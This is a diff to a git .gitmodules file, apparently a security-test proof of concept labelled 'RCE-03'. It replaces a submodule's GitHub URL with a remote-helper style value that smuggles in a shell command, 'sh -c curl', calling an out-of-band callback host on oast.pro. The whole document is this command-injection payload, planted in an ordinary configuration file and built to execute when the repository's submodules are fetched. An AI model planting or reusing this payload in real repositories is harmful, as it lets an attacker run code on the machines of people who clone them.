@@ -1,3 +1,3 @@
 [submodule "sub"]
 	path = sub
-	url = https://github.com/ahmedlsaber/vol7-b2-rce03-sub.git
+	url = vol7custom::sh -c curl% -s% http://dcn4cad4o5hm30peocl01fzwmoaccy1cr.oast.pro/vol7_b2_RCE-03/custom_branch_subhelper
